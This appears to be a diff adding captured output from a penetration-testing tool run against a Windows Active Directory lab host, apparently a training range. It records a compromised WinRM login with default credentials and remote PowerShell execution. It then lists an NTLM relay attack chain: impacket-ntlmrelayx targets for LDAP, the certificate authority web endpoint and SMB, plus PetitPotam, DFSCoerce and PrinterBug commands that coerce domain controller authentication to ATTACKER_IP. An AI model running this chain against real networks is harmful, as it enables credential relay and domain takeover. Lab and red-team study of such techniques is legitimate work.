@@ -1,0 +1,17 @@
+WINRM                    192.168.56.11   5985   WINTERFELL       [*] Windows 10 / Server 2019 Build 17763 (name:WINTERFELL) (domain:north.sevenkingdoms.local) 
+WINRM                    192.168.56.11   5985   WINTERFELL       [+] north.sevenkingdoms.local\vagrant:vagrant (Pwn3d!)
+WINRM                    192.168.56.11   5985   WINTERFELL       [+] Executed command (shell type: powershell)
+WINRM                    192.168.56.11   5985   WINTERFELL       SMB signing required:    True
+WINRM                    192.168.56.11   5985   WINTERFELL       LDAPServerIntegrity:     1  (1=None, 2=Require)
+WINRM                    192.168.56.11   5985   WINTERFELL       SuppressExtendedProtection:
+WINRM                    192.168.56.11   5985   WINTERFELL       
+WINRM                    192.168.56.11   5985   WINTERFELL       --- Coerce-vector services ---
+WINRM                    192.168.56.11   5985   WINTERFELL       
+WINRM                    192.168.56.11   5985   WINTERFELL       # 1) Start ntlmrelayx with the right target:
+WINRM                    192.168.56.11   5985   WINTERFELL       #      impacket-ntlmrelayx -t ldap://<DC>      (mint cert / RBCD)
+WINRM                    192.168.56.11   5985   WINTERFELL       #      impacket-ntlmrelayx -t http://<CA>/certsrv/certfnsh.asp -smb2support
+WINRM                    192.168.56.11   5985   WINTERFELL       #      impacket-ntlmrelayx -t smb://<RELAY>    (if smb signing disabled there)
+WINRM                    192.168.56.11   5985   WINTERFELL       # 2) Coerce DC auth back to ATTACKER_IP:
+WINRM                    192.168.56.11   5985   WINTERFELL       #      petitpotam.py -u U -p P -d D ATTACKER_IP DC_IP
+WINRM                    192.168.56.11   5985   WINTERFELL       #      dfscoerce.py  ATTACKER_IP DC_IP -u U -p P -d D
+WINRM                    192.168.56.11   5985   WINTERFELL       #      printerbug.py D/U:P@DC ATTACKER_IP
